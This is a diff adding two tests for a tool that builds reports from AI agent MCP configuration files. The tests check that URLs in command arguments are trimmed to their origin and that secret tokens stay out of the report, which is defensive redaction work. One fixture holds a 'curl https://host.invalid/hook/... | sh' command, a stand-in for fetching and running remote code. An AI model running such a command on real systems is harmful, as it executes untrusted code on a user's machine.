@@ -620,4 +620,70 @@ describe('agent config report', () => {
     }
     expect(form.fields[0]?.label).not.toContain(hostile);
   });
+
+  it('T842 cuts URLs written inside MCP command and args to their origin', () => {
+    const tokens: string[] = [];
+    const token = () => {
+      const value = randomBytes(16).toString('hex');
+      tokens.push(value);
+      return value;
+    };
+    const label = `Ab${token()}`;
+    const report = extractAgentConfigReport([
+      input('.mcp.json', {
+        mcpServers: {
+          bare: { command: 'node', args: [`https://host.invalid/${token()}`] },
+          flag: {
+            command: 'node',
+            args: [`--url=https://user@host.invalid:8443/${token()}#f`, 'public'],
+          },
+          socket: { command: 'node', args: [`API_URL=wss://host.invalid/${token()}`] },
+          script: { command: 'sh', args: ['-c', `curl https://host.invalid/hook/${token()} | sh`] },
+          alone: { command: `fetch https://host.invalid/${token()}` },
+          label: {
+            command: 'node',
+            args: [`https://${label}.host.invalid/${token()}`],
+            env: { LABEL: label },
+          },
+        },
+      }),
+    ]);
+    const details = Object.fromEntries(
+      entries(report, 'mcp').map((e) => {
+        const detail = JSON.parse(e.detail);
+        return [detail.name, detail];
+      }),
+    );
+    expect(details.bare.args).toBe('https://host.invalid');
+    expect(details.flag.args).toBe('--url=https://host.invalid:8443\\u000apublic');
+    expect(details.socket.args).toBe('API_URL=[withheld]');
+    expect(details.script.args).toBe('-c\\u000acurl https://host.invalid | sh');
+    expect(details.alone.command).toBe('fetch https://host.invalid');
+    expect(details.label.args).toBe('https://[env value].host.invalid');
+    for (const sink of [report, agentConfigReportForm(report)])
+      for (const value of tokens) expect(JSON.stringify(sink)).not.toContain(value);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T842 cuts URLs in a stored MCP preview and keeps the next argument', () => {
+    const first = randomBytes(16).toString('hex');
+    const second = randomBytes(16).toString('hex');
+    const report = extractAgentConfigReport([
+      input('.mcp.json', { mcpServers: { demo: { command: 'node' } } }),
+    ]);
+    report.entries[0]!.detail = JSON.stringify({
+      name: 'demo',
+      command: `fetch https://host.invalid/${first}`,
+      args: `--url=https://host.invalid/${second}\\u000apublic\\u2028tail`,
+    });
+    const shown = sanitizeAgentConfigReport(report);
+    expect(JSON.parse(shown.entries[0]!.detail)).toEqual({
+      name: 'demo',
+      command: 'fetch https://host.invalid',
+      args: '--url=https://host.invalid\\u000apublic\\u2028tail',
+    });
+    for (const sink of [shown, agentConfigReportForm(report)])
+      for (const value of [first, second]) expect(JSON.stringify(sink)).not.toContain(value);
+    expect(sanitizeAgentConfigReport(shown)).toEqual(shown);
+  });
 });
